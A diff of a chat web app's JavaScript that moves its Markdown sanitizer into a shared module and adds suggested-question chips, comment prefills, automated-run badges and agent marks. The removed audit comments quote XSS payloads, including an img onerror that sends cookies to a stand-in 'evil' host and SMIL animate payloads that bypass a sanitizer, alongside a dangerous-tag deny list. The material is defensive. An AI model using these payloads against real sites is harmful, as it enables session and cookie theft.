@@ -9,6 +9,7 @@ import {
 } from "./chat_onboarding.js";
 import { initChatDashboard, showSuggestionFailure, updateDashboardSuggestions } from "./chat_dashboard.js";
 import { applyInlineIcons, iconEl } from "./chat_icons.js";
+import { loadFoldCommentPrefill } from "./chat_fold_comment.js";
 import {
   chatErrorCopy,
   chatErrorTone,
@@ -334,81 +335,17 @@ window.addEventListener("pagehide", () => {
 _journeyStart("chat_load", { at: 0 });
 
 // --- Safe Markdown rendering (security audit F3) --------------------------
-// `marked` passes raw HTML straight through and ships no sanitizer, and the
-// dashboard CSP does not restrict inline event handlers, so `marked.parse(x)`
-// assigned to innerHTML is a stored-XSS sink: a chat message body like
-//   ![x](x) <img src=x onerror=fetch('//evil/'+document.cookie)>
-// authored by a co-presence peer executes in the victim's authenticated
-// session. Route EVERY marked.parse()->innerHTML through renderMarkdownSafe(),
-// which parses into an inert <template> (images don't fetch, handlers don't
-// fire there), strips dangerous elements/attributes + unsafe URL schemes, and
-// only then returns HTML for insertion. Never assign marked.parse() output to
-// innerHTML directly again.
-const _SAFE_URL_SCHEME_RE = /^(?:https?:|mailto:|tel:|#|\/|\.\/|\.\.\/|[^:]*$)/i;
-// SMIL animation elements defeat the two checks below by deferring them to
-// runtime: both operate on the attributes an element HAS, and SMIL sets an
-// attribute it does not have. Measured against this sanitizer, all three of
-// these survive it completely intact:
-//   <a href="#x"><animate attributeName="href" values="javascript:…"></a>
-//   <a><animate attributeName="xlink:href" to="javascript:…"></a>
-//   <set attributeName="onload" to="…">
-// The scheme allowlist never sees the first two — `values`/`to` are not
-// URL-bearing attribute NAMES — and the `on*` strip never sees the third,
-// because there the handler name is an attribute VALUE. `foreignObject` is
-// HTML-in-SVG; its `<script>` and `on*` payloads are removed today, but it is
-// the standard container in these chains and has no legitimate use in a chat
-// message. None of this is reachable by an honest chart: measured on real
-// matplotlib output, a figure contains zero SMIL elements and no
-// foreignObject, so blocking them costs the chart channel nothing.
-//
-// This predates the chart work — <svg> was always allowed through — but that
-// work makes inline SVG a routine, actively-instructed output shape, and the
-// threat model is not matplotlib: a co-presence peer's message renders through
-// this same path (see the header note above), and no prompt rule binds them.
-const _DANGEROUS_TAGS = new Set([
-  "script", "iframe", "object", "embed", "link", "meta",
-  "style", "base", "form", "frame", "frameset", "template",
-  "animate", "animatetransform", "animatemotion", "set", "foreignobject",
-]);
-
-function _sanitizeFragment(root) {
-  root.querySelectorAll("*").forEach((el) => {
-    if (_DANGEROUS_TAGS.has(el.tagName.toLowerCase())) {
-      el.remove();
-      return;
-    }
-    for (const attr of Array.from(el.attributes)) {
-      const name = attr.name.toLowerCase();
-      const value = attr.value || "";
-      // Drop all inline event handlers (onerror=, onload=, onclick=, …).
-      if (name.startsWith("on")) {
-        el.removeAttribute(attr.name);
-        continue;
-      }
-      // Constrain URL-bearing attributes to safe schemes; kill srcset entirely.
-      if (name === "href" || name === "src" || name === "xlink:href") {
-        if (!_SAFE_URL_SCHEME_RE.test(value.trim())) el.removeAttribute(attr.name);
-      } else if (name === "srcset") {
-        el.removeAttribute(attr.name);
-      } else if (name === "style" && /url\s*\(|expression|javascript:/i.test(value)) {
-        el.removeAttribute(attr.name);
-      }
-    }
-  });
-  return root;
-}
-
+// `marked.parse(x)` assigned to innerHTML is a stored-XSS sink (a co-presence
+// peer's message renders here too). The sanitizer lives in ONE place,
+// components/markdown_safe.js (`AgnesMarkdown.render`), shared with the
+// builder pages; route EVERY marked.parse()->innerHTML through
+// renderMarkdownSafe(). Never assign marked.parse() output to innerHTML
+// directly, and never grow a second sanitizer here.
 function renderMarkdownSafe(text) {
-  const tpl = document.createElement("template");
-  // Parsing into a <template> is inert: no network fetches, no handler firing.
-  tpl.innerHTML = marked.parse(text || "");
-  _sanitizeFragment(tpl.content);
-  // AFTER the sanitizer on purpose: the icon pass builds its <svg><use>
-  // nodes itself from allowlisted names (see chat_icons.js), so it can add
-  // nothing the sanitizer would need to see — while running it earlier would
-  // let the sanitizer's attribute walk touch nodes this pass just vouched for.
-  applyInlineIcons(tpl.content);
-  return tpl.innerHTML;
+  // The icon pass runs AFTER the sanitizer on purpose (see markdown_safe.js):
+  // it builds its <svg><use> nodes itself from allowlisted names, see
+  // chat_icons.js.
+  return window.AgnesMarkdown.render(text, applyInlineIcons);
 }
 
 let ws = null;
@@ -679,6 +616,14 @@ function _maybeOpenInitialSession() {
   });
 }
 
+/** Whether the open conversation is about an artifact (`artifact-discuss` /
+ *  `artifact-companion`) — the session row projects `artifact_chat` for those
+ *  profiles only. */
+function _isArtifactConversation() {
+  const meta = currentChatId ? _sessionsCache.find(s => s.id === currentChatId) : null;
+  return Boolean(meta && meta.artifact_chat);
+}
+
 /** Re-read the open conversation's title/agent from the sidebar cache.
  *
  *  The early deep-link restore runs BEFORE `loadSidebar()` resolves, so it has
@@ -689,12 +634,16 @@ function _resyncOpenSessionMeta() {
   if (!currentChatId) return;
   const meta = _sessionsCache.find(s => s.id === currentChatId);
   if (!meta) return;
-  // The early deep-link restore had no row to read the subject from either.
+  // The early deep-link restore had no row to read the subject from either
+  // — nor the Editor's suggested questions (issue #2983) an empty Discuss
+  // conversation offers as chips under it; both come from this same row.
   _syncSubjectLine(meta.subject);
-  if (meta.agent_id && !_currentAgentId) {
-    _currentAgentId = meta.agent_id;
-    _syncAgentIdentity();
-  }
+  _syncArtifactStarterChips(meta);
+  if (meta.agent_id && !_currentAgentId) _currentAgentId = meta.agent_id;
+  // Always: the header's agent badge reads this row, which an early deep-link
+  // restore did not have yet — so a plain-chat conversation, or one whose
+  // agent id was already known, kept an empty badge until the next open.
+  _syncAgentIdentity();
   if (meta.title && _sessionHasTurns) setThreadTitle(meta.title);
 }
 
@@ -1265,8 +1214,15 @@ function _syncSubjectLine(subject) {
   const link = $("chat-subject-link");
   const version = $("chat-subject-version");
   if (!line || !link || !version) return;
+  // The fold-request note rides on this line and is pinned per session.
+  _syncFoldCommentNote();
   if (!subject || subject.kind !== "artifact" || typeof subject.title !== "string") {
     line.hidden = true;
+    // No subject, no starter chips (issue #2983): every reset path — a
+    // failed create, an inaccessible restore, an archive — comes through
+    // here with `null`, and a chip left behind would prefill an artifact
+    // question into a conversation that is no longer about it.
+    _syncArtifactStarterChips(null);
     return;
   }
   let title = subject.title.trim() || "Untitled artifact";
@@ -1394,19 +1350,183 @@ function _artifactsFromHistory(history) {
 }
 // ---------- end artifacts strip ------------------------------------------
 
-//: The first question a Discuss conversation is pre-filled with.
+//: The first question a Discuss conversation is pre-filled with — when the
+//: artifact's Editor wrote no suggested questions of their own.
 const ARTIFACT_STARTER_PROMPT = "Summarize this artifact and its key numbers.";
+//: The composer's input generation (`_composerInputGen`, declared with the
+//: composer state below) the generic starter was inserted at, null when it was not
+//: (or was already replaced). Chips arriving later replace the starter only
+//: while this still equals `_composerInputGen`.
+let _starterPrefillGen = null;
 
-/** Pre-fill — never send — the composer of a conversation opened by
- *  `/chat?artifact=`, and focus it. A GET never sends a message on the
- *  reader's behalf; the reader decides. A composer already holding text (a
- *  recovered draft) is left alone. */
-function _prefillArtifactStarter() {
+/** Whether the open conversation's cached row already says the Editor wrote
+ *  suggested questions — in which case the chips are on their way with the
+ *  history fetch and the generic starter must not be inserted at all. */
+function _sessionCarriesSuggestedQuestions() {
+  const meta = _sessionsCache.find(s => s.id === currentChatId);
+  const questions = meta && meta.subject && meta.subject.kind === "artifact" ? meta.subject.suggested_questions : null;
+  return Array.isArray(questions) && questions.length > 0;
+}
+
+/** The Editor's suggested questions (issue #2983) as chips under the
+ *  "Discussing" line, from the session's `subject.suggested_questions`,
+ *  for a conversation that has not started. "Started" is `_sessionHasTurns`
+ *  — what the history fetch proved — never the title: a session can be
+ *  renamed while it is still empty (rename_session), and a renamed empty
+ *  discussion keeps its chips. Rendered by the shared
+ *  js/suggested_questions.js component (textContent only — author text).
+ *  A click PREFILLS the composer (`fillComposer`: the reader sees and edits
+ *  the question before it costs a turn, and presses Send) — never sends.
+ *  The chips stay, so another can be picked, until the conversation has a
+ *  turn (`_markConversationStarted`) or the subject is reset
+ *  (`_syncSubjectLine(null)` — a failed create, an inaccessible restore, a
+ *  session archived or switched), so a click can never put an artifact
+ *  question into a context-less chat. Returns how many chips are showing,
+ *  0 when none. */
+function _syncArtifactStarterChips(meta) {
+  const box = $("chat-artifact-questions");
+  const chips = window.suggestedQuestionChips;
+  if (!box || !chips) return 0;
+  const subject = meta && meta.subject;
+  const questions = subject && subject.kind === "artifact" ? subject.suggested_questions : null;
+  // Only once THIS conversation's history has loaded and shown no turns:
+  // the sidebar can resolve before the history fetch, and `_sessionHasTurns`
+  // is false until that fetch says otherwise, so an earlier draw would show
+  // chips for a conversation that turns out to have messages.
+  if (!Array.isArray(questions) || !questions.length || _sessionHasTurns || _historyLoadedFor !== currentChatId) {
+    chips.clear(box);
+    return 0;
+  }
+  const n = chips.render(box, questions, (text) => {
+    fillComposer(text);
+    // Not a dashboard suggestion chip: a seed one of those left behind must
+    // not be recorded as accepted when this question is sent.
+    _composerSeed = null;
+  });
+  // The chips replace the generic starter: `newChat` resolves after the
+  // sidebar fetch, not after the history fetch that draws these, so on a
+  // slow history the deep link may already have put the fixed first question
+  // in the composer. Cleared only while it is exactly that text and the
+  // reader has not typed since it went in — an edit is theirs to keep.
+  const ta = $("chat-input");
+  if (n && ta && ta.value === ARTIFACT_STARTER_PROMPT && _starterPrefillGen !== null && _starterPrefillGen === _composerInputGen) {
+    _setComposerText(ta, "");
+    autosizeComposer();
+  }
+  _starterPrefillGen = null;
+  return n;
+}
+
+function _artifactStarterChipsShown() {
+  const box = $("chat-artifact-questions");
+  return !!box && !box.hidden;
+}
+
+/** Pre-fill — never send — the composer of the conversation `sessionId`
+ *  opened by `/chat?artifact=`, and focus it. A GET never sends a message on
+ *  the reader's behalf; the reader decides. A composer already holding text
+ *  (a recovered draft) is left alone.
+ *
+ *  `sessionId` is the session `newChat` created — captured before its first
+ *  await, and what it resolves with. `newChat` goes on to await the agent
+ *  list and a sidebar refresh AFTER the session is open, and the reader can
+ *  click another conversation meanwhile; reading `currentChatId` here would
+ *  then name THAT one, and the starter (and the request below) would land
+ *  in a conversation about something else. If the created session is no
+ *  longer current, nothing is touched.
+ *
+ *  With `&comment=<thread id>` (the detail page's "Incorporate into a new
+ *  version" on an open comment, #2983) the prefill is that request instead,
+ *  built by chat_fold_comment.js from the comment it fetches as the current
+ *  user — the URL never carries the text. The starter goes in first so the
+ *  page is never blank while the comment loads; the request replaces it
+ *  only if the person has not typed meanwhile — counted from the moment the
+ *  starter went in (`_composerInputGen`), because the text alone cannot
+ *  tell an untouched starter from a draft edited and undone back to the
+ *  same words. A comment that cannot be read yields no request, and the
+ *  starter simply stays. */
+function _prefillArtifactStarter(artifactRef, commentId, sessionId, inputGenAtStart) {
+  if (!sessionId || currentChatId !== sessionId) return;
+  // `newChat` awaited the agent list and a sidebar refresh with the
+  // composer live: a conversation that already has a turn, a send in
+  // flight, or a composer touched since `newChat` started (its input
+  // generation moved past `inputGenAtStart`, captured before the call) is
+  // the person's — nothing is pre-filled over it.
+  if (_sessionHasTurns || _turnInFlight) return;
+  if (Number.isInteger(inputGenAtStart) && _composerInputGen !== inputGenAtStart) return;
   const ta = $("chat-input");
   if (!ta || ta.value.trim()) return;
+  // The Editor's suggested questions (issue #2983) stand in for the generic
+  // starter: none is inserted when their chips are showing or the created
+  // row already carries questions (the chips come with the history fetch,
+  // which may be after `newChat` resolved). A fold request is the person's
+  // explicit ask and is pre-filled regardless — the chips then leave it be.
+  if (!commentId && (_artifactStarterChipsShown() || _sessionCarriesSuggestedQuestions())) return;
   _setComposerText(ta, ARTIFACT_STARTER_PROMPT);
+  _starterPrefillGen = commentId ? null : _composerInputGen;
   autosizeComposer();
   ta.focus();
+  if (!commentId) return;
+  const untouched = _composerInputGen;
+  loadFoldCommentPrefill(artifactRef, commentId).then((fold) => {
+    // Still the conversation the request was asked for, still untouched,
+    // still not under way.
+    if (!fold || currentChatId !== sessionId) return;
+    if (_sessionHasTurns || _turnInFlight) return;
+    if (_composerInputGen !== untouched) return;
+    if (ta.value.trim() !== ARTIFACT_STARTER_PROMPT) return;
+    _setComposerText(ta, fold.text);
+    autosizeComposer();
+    ta.focus();
+    _setFoldCommentNote(sessionId, fold.label, fold.text);
+  });
+}
+
+//: Which comment the fold request in the composer is about — `{chatId,
+//: label, text}` — for the reader's eyes only. The label is a commenter's
+//: text: it is shown as a text-only note in the "Discussing:" line and is
+//: never part of the request itself (chat_fold_comment.js explains why).
+//: `text` is the request as pre-filled: the note describes THAT text, and
+//: lives exactly as long as the composer still holds it.
+let _foldCommentNote = null;
+
+function _setFoldCommentNote(chatId, label, text) {
+  _foldCommentNote =
+    chatId && typeof label === "string" && label && typeof text === "string" && text
+      ? { chatId, label, text: text.trim(), inputGen: _composerInputGen }
+      : null;
+  _syncFoldCommentNote();
+}
+
+/** Draw the note — or drop it for good. It is kept only while the
+ *  conversation it was pinned to is still current, the person has not typed
+ *  in the composer since the request was pre-filled (`inputGen`, the
+ *  composer's input-event count when the note was set — an edit undone back
+ *  to the same words is still their text now), AND the composer holds the
+ *  pre-filled request verbatim (a programmatic replacement fires no input
+ *  event). Once the request is sent (the composer is emptied), edited,
+ *  replaced, or another conversation is opened, the note is gone and does
+ *  not come back. Called from every path that changes the composer's text
+ *  or the open session. textContent only. */
+function _syncFoldCommentNote() {
+  const note = $("chat-subject-comment");
+  const pinned = _foldCommentNote;
+  if (!pinned) {
+    if (note) note.textContent = "";
+    return;
+  }
+  const ta = $("chat-input");
+  const typed = _composerInputGen !== pinned.inputGen;
+  const holdsRequest = !!ta && ta.value.trim() === pinned.text;
+  if (pinned.chatId !== currentChatId || typed || !holdsRequest) {
+    _foldCommentNote = null;
+    if (note) note.textContent = "";
+    return;
+  }
+  if (!note) return;
+  let label = pinned.label.trim();
+  if (label.length > SUBJECT_TITLE_MAX) label = label.slice(0, SUBJECT_TITLE_MAX - 1) + "…";
+  note.textContent = `· incorporating comment “${label}”`;
 }
 
 // ---------- Mermaid diagrams ----------------------------------------------
@@ -1414,8 +1534,8 @@ function _prefillArtifactStarter() {
 //
 // 1. It must NOT go through renderMarkdownSafe. Mermaid's output carries a
 //    <style> block that every one of its class-based colours depends on, and
-//    `style` is in _DANGEROUS_TAGS — sanitizing mermaid's SVG would strip its
-//    appearance and leave a grey skeleton. So the fence survives sanitization
+//    `style` is in _DANGEROUS_TAGS (markdown_safe.js) — sanitizing mermaid's
+//    SVG would strip its appearance and leave a grey skeleton. So the fence survives sanitization
 //    as an ordinary code block (inert text), and only afterwards do we hand
 //    the SOURCE to mermaid and insert what it returns. The untrusted thing is
 //    the diagram source; `securityLevel: 'strict'` is mermaid's own answer to
@@ -2688,6 +2808,12 @@ function renderFactsScopeLine(bubble) {
 //: suggestion.
 let _composerSeed = null;
 
+//: How many `input` events the composer has seen — bumped by its listener,
+//: never by a programmatic assignment. A deferred prefill compares it with
+//: the value it captured to learn whether the person typed meanwhile,
+//: which the text alone cannot say (edit, undo: same words, but theirs).
+let _composerInputGen = 0;
+
 /** Replace the composer's text programmatically — history recall, a slash
  *  pick, a landing starter. None of these came from a suggestion chip, so
  *  whatever seed the composer held is dropped: sending the recalled prompt
@@ -2697,6 +2823,8 @@ function _setComposerText(ta, value) {
   if (_composerHeld) return;
   ta.value = value;
   _composerSeed = null;
+  // A fold request replaced by anything else takes its note with it.
+  _syncFoldCommentNote();
 }
 
 //: True while a submit is waiting for an existing conversation's socket to come
@@ -3162,6 +3290,30 @@ let _sessionsCache = [];
  *  Topnav is unaffected — its conversations column is full-height and uncapped. */
 const RAIL_RECENT_LIMIT = 5;
 
+/** A conversation the caller never started: a scheduled run, or one agent
+ *  delegating a sub-request to another. Both create a REAL session owned by
+ *  the caller, which is why they have always appeared in this list,
+ *  indistinguishable from work someone actually did.
+ *
+ *  Read off `unattended`, which the server derives from the RUN'S OWN TRIGGER.
+ *  It used to be `surface === "api"`, and that was wrong: `agnes chat <slug>`
+ *  opens an API-surface session too, so a conversation someone was actively
+ *  typing in their terminal was labelled "Automated" and dropped out of their
+ *  own sidebar.
+ *
+ *  They are kept out of the RECENT feed and nowhere else. The feed is five
+ *  rows whose job is "put me back into what I was doing", and one agent on a
+ *  daily schedule produces thirty conversations a month — enough to push a
+ *  person's own work off the bottom of it within a week. They stay on /chats
+ *  (which has a filter and a search box) and keep their pin if they have one:
+ *  pinning is an explicit "keep this in front of me" and outranks this rule.
+ *
+ *  The OPEN conversation is exempt too (see below) — being inside a
+ *  conversation that is missing from the list beside it reads as a bug. */
+function _isBackgroundRun(s) {
+  return s && s.unattended && s.id !== currentChatId;
+}
+
 /** Whether a conversation earns a row in the history list: only once it has a
  *  persisted message. A session row exists the moment "+ New chat" is
  *  clicked, long before anything is said in it — and drawing that row is what
@@ -3215,7 +3367,7 @@ async function loadSidebar() {
     // recent work, and the rest lives on /chats behind the rail's Chats row.
     // See RAIL_RECENT_LIMIT for why a cap is right here and was wrong before
     // that page existed. Pins are above and uncapped.
-    const recent = shown.filter(s => !s.pinned).slice(0, RAIL_RECENT_LIMIT);
+    const recent = shown.filter(s => !s.pinned && !_isBackgroundRun(s)).slice(0, RAIL_RECENT_LIMIT);
     for (const s of recent) ul.appendChild(_makeSidebarItem(s));
   } else {
     // TOPNAV — the full-height conversations column, unchanged: five date
@@ -3288,10 +3440,13 @@ function _makeSidebarItem(s) {
     li.dataset.pinned = "1";
     li.classList.add("is-pinned");
   }
-  li.title = s.title || `Untitled · ${s.id}`;
+  // Both carry the agent too: the mark below is `aria-hidden`, so this is
+  // where a monogram becomes a name — on hover, and for a screen reader.
+  const describe = (window.agentMark && window.agentMark.describe) || ((_s, t) => t);
+  li.title = describe(s, s.title || `Untitled · ${s.id}`);
   li.setAttribute("role", "button");
   li.tabIndex = 0;
-  li.setAttribute("aria-label", `Open ${s.title || "untitled conversation"}`);
+  li.setAttribute("aria-label", `Open ${describe(s, s.title || "untitled conversation")}`);
   // The journey starts on the gesture and is claimed by the open it makes
   // (`_journeyClaimOpen`), which is what tells it apart from any other open.
   li.onclick = () => { _journeyStart("chat_open"); openSession(s.id); };
@@ -3302,6 +3457,14 @@ function _makeSidebarItem(s) {
       openSession(s.id);
     }
   });
+
+  // WHO answered, before the title — a fixed 20px slot the title flexes
+  // against, so a long conversation name truncates and the mark never does.
+  // A conversation with no agent to name (one predating the column, a Preview's
+  // scratch identity, an agent that no longer resolves) gets an EMPTY tile, so
+  // that row's title still starts where every other row's does.
+  const mark = window.agentMark && window.agentMark.el(s);
+  if (mark) li.appendChild(mark);
 
   const label = document.createElement("span");
   label.className = "cloud-chat-list-label";
@@ -3329,6 +3492,16 @@ function _makeSidebarItem(s) {
     badge.className = "cloud-chat-surface-badge";
     badge.textContent = "Slack";
     badge.setAttribute("aria-hidden", "true");  // label already names the row
+    li.appendChild(badge);
+  } else if (s.unattended) {
+    // Same question as the Slack pill — where did this conversation come from
+    // — for the answer "you didn't start it". A scheduled run or a delegation
+    // (see _isBackgroundRun); these reach the rail only when pinned or open,
+    // but /chats lists every one of them and they must read the same there.
+    const badge = document.createElement("span");
+    badge.className = "chat-origin-badge";
+    badge.textContent = "Automated";
+    badge.setAttribute("aria-hidden", "true");
     li.appendChild(badge);
   }
 
@@ -3612,6 +3785,24 @@ function _takeArtifactIdFromUrl() {
   }
 }
 
+/** `&comment=<thread id>` next to `?artifact=` — the detail page's
+ * "Incorporate into a new version" on an open comment (#2983). Only the ID is
+ * read; the request it pre-fills is built from the comment the page fetches
+ * (chat_fold_comment.js), never from anything else in the URL. Consumed and
+ * stripped the same way as `?artifact=`, so a reload never re-seeds it. */
+function _takeFoldCommentIdFromUrl() {
+  try {
+    const url = new URL(window.location.href);
+    const id = url.searchParams.get("comment");
+    if (!id) return null;
+    url.searchParams.delete("comment");
+    window.history.replaceState({}, "", url.toString());
+    return id;
+  } catch (_) {
+    return null;
+  }
+}
+
 /** Keep ``?session=<id>`` in the address bar aligned with the OPEN
  * conversation (issue #1914) — refreshing re-reads this into
  * ``data-initial-session`` (chat.html) and reopens the same session instead
@@ -3747,6 +3938,8 @@ function _noteIncomingActivity() {
 function _markConversationStarted() {
   _sessionHasTurns = true;
   _sessionEmptyConfirmed = false;
+  // A started conversation offers no starter chips (issue #2983).
+  _syncArtifactStarterChips(null);
   _syncAgentIdentity();
   const meta = _sessionsCache.find(s => s.id === currentChatId);
   setThreadTitle(meta && meta.title ? meta.title : "Untitled chat");
@@ -3763,6 +3956,10 @@ function _markConversationNotStarted() {
   _sessionHasTurns = false;
   _syncAgentIdentity();
   setThreadTitle(null);
+  // The empty state comes back whole: a Discuss conversation whose first
+  // send never started gets the Editor's suggested questions again (issue
+  // #2983) — `_markConversationStarted` cleared them before the send.
+  _syncArtifactStarterChips(_sessionsCache.find(s => s.id === currentChatId) || null);
 }
 
 /** The name to show for an agent. User-authored, so every caller writes it
@@ -3823,10 +4020,42 @@ function _syncAgentIdentity() {
   const badge = $("chat-thread-agent");
   if (!badge) return;
   const agent = _namedAgentForSession();
-  // Withheld for the default agent: that is the plain chat, and badging the
-  // ordinary case is how a badge stops being read.
-  badge.textContent = agent ? _agentLabel(agent) : "";
-  badge.hidden = !agent;
+  const name = _agentLabel(agent);
+
+  // The DEFAULT agent is named here too. It used to be the one
+  // conversation that said nothing about who was answering, on the reasoning
+  // that badging the ordinary case is how a badge stops being read — sound,
+  // and it produced a product where most conversations had no visible author
+  // at all. The fix is not to make the common case louder but to give it its
+  // own register: a neutral glyph and the instance's name, against the agent
+  // accent and a monogram for one you built. See agent_mark.css.
+  const meta = _sessionsCache.find(s => s.id === currentChatId);
+  badge.textContent = "";
+  // Cleared on EVERY pass, not only in the branch that sets them: switching
+  // from a removed agent's conversation into one the fallback below handles
+  // would otherwise leave that conversation wearing `is-gone`.
+  badge.classList.remove("is-plain", "is-gone");
+  if (meta && window.agentMark) {
+    // `register` rather than `el` here: the list wants an empty tile to keep
+    // its left edge straight, but a CHIP with nothing to say is hidden
+    // outright below, and an invisible box inside it is just litter.
+    if (window.agentMark.register(meta)) badge.appendChild(window.agentMark.el(meta));
+    const who = window.agentMark.label(meta, window.agentMark.brand());
+    // textContent, not a template into innerHTML: the name is user-authored.
+    badge.appendChild(document.createTextNode(who));
+    badge.title = meta.agent_deleted
+      ? `${meta.agent_name} has been removed — this is what it answered before it was`
+      : `This conversation runs as ${who} — start a new chat to talk to someone else`;
+    badge.hidden = !who;
+    badge.classList.toggle("is-plain", !!meta.agent_is_default);
+    badge.classList.toggle("is-gone", !!meta.agent_deleted);
+  } else {
+    // No cached row yet (a session opened before the list settled): fall back
+    // to the named-agent path this had before, which at worst says nothing.
+    badge.textContent = name;
+    badge.title = agent ? `This conversation runs as ${name} — start a new chat to talk to someone else` : "";
+    badge.hidden = !agent;
+  }
 }
 
 /** The caller's named agents, most recently talked to first.
@@ -4740,7 +4969,7 @@ function _submitFailureNotice(err) {
     // dialogs, not red in one and amber in the other.
     tone: cause === UNREACHABLE ? "error" : requestErrorTone(status, code),
     // Only the cap names anything: it is the one refusal whose next step
-    // ("delete one") needs to say WHICH.
+    // ("wait for one, or delete it") needs to say WHICH.
     items: code === "concurrency_cap" ? _openConversationTitles(detail && detail.sessions) : [],
   };
 }
@@ -4844,6 +5073,7 @@ async function newChat(agentSlug, artifactId) {
     paused: false,
     status: null,
     subject: created.subject || null,
+    artifact_chat: created.artifact_chat || null,
   });
   // A pending `chat_new` is this create's; the open below claims it.
   _journeyTag("chat_new", "opening");
@@ -4884,6 +5114,10 @@ async function newChat(agentSlug, artifactId) {
   } catch (err) {
     console.warn("chat: sidebar refresh failed after opening new session", err);
   }
+  // The session this call created — NOT `currentChatId`, which the reader
+  // may have re-pointed during the two awaits above. A caller that wants to
+  // act on the new conversation (the `/chat?artifact=` prefill) pins to this.
+  return created.id;
 }
 
 /** A chat_id for an upload that may fire before any session exists (paste,
@@ -4928,6 +5162,10 @@ async function _ensureUploadChatId() {
  *  moment a render wipes the panel and set again only by a fetch that
  *  succeeded, so a failed or superseded load can never pass for "unchanged". */
 let _renderedHistory = { chatId: null, fingerprint: null };
+//: Which conversation's history the last successful fetch was for — the only
+//: proof that "no turns" means no turns. `_sessionHasTurns` starts out false
+//: on a switch, so before this equals `currentChatId` it is not evidence.
+let _historyLoadedFor = null;
 
 /** A cheap identity for one `/messages` payload: message ids, roles, a digest
  *  of each body and the tool-call counts, in order. Notices a turn that landed
@@ -5048,6 +5286,7 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
   // Nothing trustworthy is on screen from here until the fetch below lands —
   // `reconcileHistory` must not take a failed or half-done load for a render.
   _renderedHistory = { chatId: null, fingerprint: null };
+  _historyLoadedFor = null;
   // The wipe above detached every card, so the per-turn maps are now holding
   // nodes that are no longer on screen. That was already harmless for the
   // result frames (renderToolCallEnd would update a detached node nobody can
@@ -5077,6 +5316,7 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
     // This payload is what the rest of the function draws — the identity
     // `reconcileHistory` compares its own fetch against.
     _renderedHistory = { chatId, fingerprint: _historyFingerprint(history) };
+    _historyLoadedFor = chatId;
   } catch (err) {
     if (gen !== _openGeneration) return { ok: true, error: null, count: 0, superseded: true };
     // The skeleton promised a transcript was on its way; a failed fetch has
@@ -5136,6 +5376,10 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
     // would be the same clobber `_openGeneration` guards everywhere else.
     if (gen !== _openGeneration) return { ok: true, error: null, count: 0, superseded: true };
     if (switching) _clearHistoryLoading();
+    // Proven empty: an artifact discussion offers the Editor's suggested
+    // questions (issue #2983) — by this proof, never by the title, since a
+    // rename does not need a turn.
+    _syncArtifactStarterChips(_sessionsCache.find(s => s.id === chatId) || null);
     const agent = _agentById(_currentAgentId);
     if (agent && agent.greeting) {
       hideCapabilities();
@@ -5208,6 +5452,11 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
   // (not maybeScrollToBottom): this is a fresh render, so there is no reading
   // position to protect, and the container's scrollTop is 0 either way.
   if (history.length > 0) scrollToLatestMessage();
+  // The transcript was just redrawn from what is persisted, which carries no
+  // file chips: the session-files module puts them back on the answers. Here,
+  // not in openSession, because a reconcile and a `full_refresh` redraw the
+  // transcript through this same function.
+  document.dispatchEvent(new CustomEvent("agnes:history-rendered", { detail: { chatId } }));
   // TEAG-126: what the reload's OWN persisted tail says the last user turn
   // was — `null` when there is none. Informational: the bounded page cannot
   // decide whether a submit landed (past 500 rows its tail is not the
@@ -5470,6 +5719,13 @@ async function openSession(chatId, wsUrlOverride, { restoring = false, reconnect
   // Only a genuinely different conversation starts out "no turns yet";
   // loadAndRenderHistory raises the flag again if this one has messages.
   if (_switchingSession) _sessionHasTurns = false;
+  // The Editor's suggested questions (issue #2983), for a conversation with
+  // no turns yet. A re-open of the same conversation already knows whether
+  // it has any (the flag above is untouched) and draws or clears them now; a
+  // switch cannot know until the history fetch below answers, so it clears
+  // them and leaves the answer to `loadAndRenderHistory` — its empty branch
+  // draws them, `_markConversationStarted` clears them.
+  _syncArtifactStarterChips(_switchingSession ? null : meta);
   // ...and nothing is known about the new conversation's emptiness until its
   // history request answers. Cleared on EVERY open, switch or not: a
   // `full_refresh` re-opens the same conversation and its fetch can fail too.
@@ -5873,6 +6129,9 @@ function handleFrame(frame) {
       break;
     case "question_resolved":
       resolveQuestionCard(frame);
+      break;
+    case "question_answer_refused":
+      reopenQuestionCard(frame);
       break;
     // The terminal frames below all disarm the long-run notification nudge —
     // a turn that has stopped is no longer worth offering to be pinged about
@@ -7230,12 +7489,21 @@ function _persistPendingSubmits(chatId) {
       unsent: !!p.unsent,
       ...(p.refused ? { refused: true } : {}),
       ...(Array.isArray(p.artifacts) && p.artifacts.length ? { artifacts: p.artifacts } : {}),
+      ...(_persistableAttachments(p.attachments).length ? { attachments: _persistableAttachments(p.attachments) } : {}),
     }));
     if (rows.length) sessionStorage.setItem(key, JSON.stringify(rows));
     else sessionStorage.removeItem(key);
   } catch (_) {
     /* storage unavailable (private browsing, quota) — the tracker still works for this page's life */
   }
+}
+
+/** The files a row can carry across a refresh: the ones that finished
+ *  uploading (a path in the workspace). */
+function _persistableAttachments(items) {
+  return (Array.isArray(items) ? items : [])
+    .filter((a) => a && a.status === "ready" && a.path)
+    .map((a) => ({ uploadName: a.uploadName, path: a.path, kind: a.kind }));
 }
 
 function _rehydratePendingSubmits(chatId) {
@@ -7258,6 +7526,7 @@ function _rehydratePendingSubmits(chatId) {
       unsent: !!r.unsent,
       ...(r.refused ? { refused: true } : {}),
       ...(Array.isArray(r.artifacts) && r.artifacts.length ? { artifacts: r.artifacts } : {}),
+      ...(Array.isArray(r.attachments) && r.attachments.length ? { attachments: r.attachments.map((a) => ({ ...a, status: "ready" })) } : {}),
     });
   }
 }
@@ -7350,8 +7619,13 @@ function _markUnsent(id, p) {
     // Disabled at once: the send takes an await or two, and a double-click
     // is faster than that.
     resend.disabled = true;
-    if (p.refused) _restoreRefusedSubmit(id);
-    else void _resendUnsentSubmit(id);
+    if (p.refused) {
+      // A Restore that could not go through (the chips or files would not
+      // fit beside the staged ones) leaves the row, and the button, in play.
+      if (!_restoreRefusedSubmit(id)) resend.disabled = false;
+    } else {
+      void _resendUnsentSubmit(id);
+    }
   });
   const discard = document.createElement("button");
   discard.type = "button";
@@ -7479,6 +7753,7 @@ async function _resendUnsentSubmit(id) {
   }
   _unmarkUnsent(p);
   if (Array.isArray(p.artifacts) && p.artifacts.length) _resendArtifacts.set(id, p.artifacts);
+  if (Array.isArray(p.attachments) && p.attachments.length) _resendAttachments.set(id, p.attachments);
